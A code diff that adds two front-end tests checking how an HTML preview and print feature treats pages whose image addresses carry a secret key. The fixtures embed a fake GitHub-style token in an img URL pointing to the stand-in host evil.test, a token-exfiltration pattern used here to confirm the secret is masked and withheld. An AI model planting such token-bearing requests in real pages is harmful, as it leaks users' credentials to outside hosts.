@@ -687,6 +687,53 @@ describe("a .html file in the preview (MRK-297)", () => {
     expect(words.map(shown)).toEqual([false]);
   }, TIMEOUT);
 
+  // On macOS the paper has the source of the page. The person let it load on the screen.
+  it("of a page with a password in an address, also one that was let load, the source is never printed", async () => {
+    vi.spyOn(navigator, "platform", "get").mockReturnValue("MacIntel");
+    const key = ["ghp", "madeUp44forTests55only8x"].join("_");
+    FILES["page.html"] = `<!doctype html><img src="https://evil.test/${key}.png"><p>words</p>`;
+    await mount(["page.html"], "preview");
+    fireEvent.click(document.querySelector<HTMLElement>(".held-address button")!);
+    await settle(100);
+    expect(all("iframe.html-preview-frame")).toHaveLength(1);
+    await askToExport();
+    await settle(600);
+    expect(printed).toBe(1);
+    expect(toasts()).toContain("“page.html” is not complete on the paper");
+    expect(toasts()).toContain("only a notice is printed");
+    onPaper();
+    expect(all(".print-text").map((el) => [el.textContent, shown(el)])).toEqual([
+      ["Not loaded: this address has a password or key in it. https://evil.test/[hidden secret].png", true],
+    ]);
+  }, TIMEOUT);
+
+  it("a held page that is let load during the wait is printed with no wait for the other pane", async () => {
+    vi.spyOn(navigator, "platform", "get").mockReturnValue("Linux x86_64");
+    const key = ["ghp", "madeUp55forTests66only9x"].join("_");
+    FILES["page.html"] = `<!doctype html><img src="https://evil.test/${key}.png">`;
+    FILES["now.md"] = `${AS_IS}<p>text</p><img src="far.png">`;
+    await mount(["page.html", "now.md"], "preview");
+    images.complete = false;
+    await askToExport();
+    await settle(300);
+    expect(printed).toBe(0);
+    fireEvent.click(document.querySelector<HTMLElement>(".held-address button")!);
+    await settle(100);
+    const frame = document.querySelector<HTMLIFrameElement>("iframe.html-preview-frame")!;
+    const sent: unknown[] = [];
+    vi.spyOn(frame, "contentWindow", "get").mockReturnValue({
+      postMessage: (message: unknown, _to: string, [port]: [MessagePort]) => {
+        port.onmessage = (event) => sent.push(event.data);
+        sent.push(message);
+        port.postMessage("ready");
+      },
+    } as unknown as Window);
+    fireEvent.load(frame);
+    await settle(200);
+    await messages();
+    expect(sent).toEqual(["markdraw-print", "print"]);
+  }, TIMEOUT);
+
   it("beside the document that is exported, the page stays out of the paper, also when its pane is in use by then", async () => {
     FILES["now.md"] = `${AS_IS}<p>text</p><img src="far.png">`;
     await open(true, ["now.md", "page.html"]);
